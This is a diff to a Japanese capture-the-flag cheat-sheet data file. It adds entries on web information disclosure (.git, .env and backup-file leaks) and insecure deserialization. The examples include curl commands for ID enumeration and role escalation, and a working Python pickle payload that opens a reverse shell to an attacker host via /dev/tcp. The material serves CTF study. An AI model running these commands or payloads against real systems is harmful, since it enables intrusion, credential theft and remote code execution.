@@ -96,5 +96,19 @@ window.CTF_DATA.push(
  usage:["① IDを1, 2, 3... と変えてアクセス","② 一般ユーザーで /admin にアクセス","③ HTTPメソッドを変えてみる（GET→PUT等）"],
  examples:[{label:"IDORテスト",cmd:"curl -i -b 'session=COOKIE' '{{URL}}/api/users/2'"},{label:"管理者ページ",cmd:"curl -i -b 'session=COOKIE' '{{URL}}/admin'"},{label:"メソッド変更",cmd:"curl -i -X PUT -b 'session=COOKIE' -d 'role=admin' '{{URL}}/api/users/1'"},{label:"IDを連番で総当たり",cmd:"for i in $(seq 1 20); do echo \"=== $i ===\"; curl -s -b 'session=COOKIE' '{{URL}}/api/users/$i'; echo; done"}],
  cautions:["UUIDでもレスポンス内で他のUUIDが漏れていることがある","水平（他ユーザー）と垂直（管理者）の両方を試す"],
- refs:["PortSwigger: Access Control https://portswigger.net/web-security/access-control"],tags:["idor","アクセス制御","権限昇格","api"],updated:"2026-12-22"}
+ refs:["PortSwigger: Access Control https://portswigger.net/web-security/access-control"],tags:["idor","アクセス制御","権限昇格","api"],updated:"2026-12-22"},
+{id:"web-info-leak",genre:"Web",category:"まず確認",title:"情報漏洩・ソースコード流出",titleEn:"Information disclosure / source code leak",
+ summary:"開発時のファイルがそのまま残っていることがある。.git、バックアップファイル、設定ファイルからソースコードや認証情報を取得。",
+ prerequisites:"Webサイトを発見したらgobusterと並行して確認。",
+ usage:["① よくある漏洩パスを手動で確認","② .gitディレクトリが公開されていたらソースコードを復元","③ バックアップファイル（.bak, .swp, ~）を探す","④ 見つけたソースコードから認証情報やロジックの脆弱性を探す"],
+ examples:[{label:".gitの確認",cmd:"curl -s '{{URL}}/.git/HEAD'"},{label:".gitからソースコード復元",cmd:"git-dumper '{{URL}}/.git' ./dumped_source"},{label:"よくある漏洩パス一括チェック",cmd:"for f in .git/HEAD .env .env.bak config.php.bak wp-config.php.bak .htaccess .DS_Store; do echo \"=== $f ===\"; curl -s -o /dev/null -w '%{http_code}' '{{URL}}/$f'; echo; done"},{label:"vim swapファイル",cmd:"curl -s '{{URL}}/.index.php.swp' -o recovered.swp && vim -r recovered.swp"},{label:"phpinfo（環境情報の漏洩）",cmd:"curl -s '{{URL}}/phpinfo.php' | grep -iE 'document_root|server_admin|db_'"},{label:"バックアップの拡張子候補",cmd:"# .bak .old .orig .save .swp .php~ .php.bak\n# index.php.bak, config.php.old 等をgobuster -x で探す"}],
+ cautions:[".git/HEAD が見えたら git-dumper（pip install git-dumper）で丸ごと復元できる",".DS_Store（macOSが自動生成）にディレクトリ内のファイル名一覧が入っている","gobuster -x bak,old,swp,txt,php~ で拡張子も探す"],
+ refs:["git-dumper https://github.com/arthaud/git-dumper"],tags:[".git","バックアップ",".env","情報漏洩","ソースコード"],updated:"2026-12-23"},
+{id:"web-deserialization",genre:"Web",category:"サーバー側攻撃",title:"デシリアライゼーション攻撃",titleEn:"Insecure deserialization",
+ summary:"シリアライズ（オブジェクト→文字列変換）されたデータを改ざんして、サーバー側で任意のコードを実行する。PHP・Python・Javaで手法が異なる。",
+ prerequisites:"Cookie や POST データにBase64エンコードされたオブジェクトらしき値があるとき。エラーにunserialize、pickle、ObjectInputStream等が出たとき。",
+ usage:["① シリアライズ形式を特定（PHP: O:4:..., Python: pickle, Java: rO0AB...）","② PHP: プロパティを改ざんして権限昇格やファイル操作","③ Python pickle: __reduce__で任意コマンド実行","④ Java: ysoserial でペイロード生成"],
+ examples:[{label:"PHP: Base64デコードして中身確認",cmd:"echo 'COOKIE_VALUE' | base64 -d"},{label:"PHP: オブジェクトの改ざん例",cmd:"# O:4:\"User\":2:{s:4:\"name\";s:5:\"admin\";s:4:\"role\";s:5:\"admin\";}\n# → 値を書き換えて base64 エンコードして送信"},{label:"Python pickle: RCE",cmd:"python3 -c \"\nimport pickle,base64,os\nclass Exploit:\n  def __reduce__(self):\n    return (os.system, ('bash -c \\\"bash -i >& /dev/tcp/{{LHOST}}/4444 0>&1\\\"',))\nprint(base64.b64encode(pickle.dumps(Exploit())).decode())\""},{label:"Java: デシリアライゼーション検出",cmd:"# rO0AB で始まるBase64 → Javaシリアライズ\n# ysoserial でペイロード生成"},{label:"curlで改ざんデータ送信",cmd:"curl -i -b 'session=改ざん後のBase64値' '{{URL}}/dashboard'"}],
+ cautions:["PHPのunserializeはマジックメソッド（__wakeup, __destruct, __toString）が自動実行される","Python pickleは信頼できないデータを読み込むだけでRCE。非常に危険","ソースコードが読めるなら、どのクラスがunserializeされるか確認する"],
+ refs:["PortSwigger: Deserialization https://portswigger.net/web-security/deserialization","ysoserial https://github.com/frohoff/ysoserial"],tags:["デシリアライゼーション","pickle","unserialize","php","java"],updated:"2026-12-23"}
 );
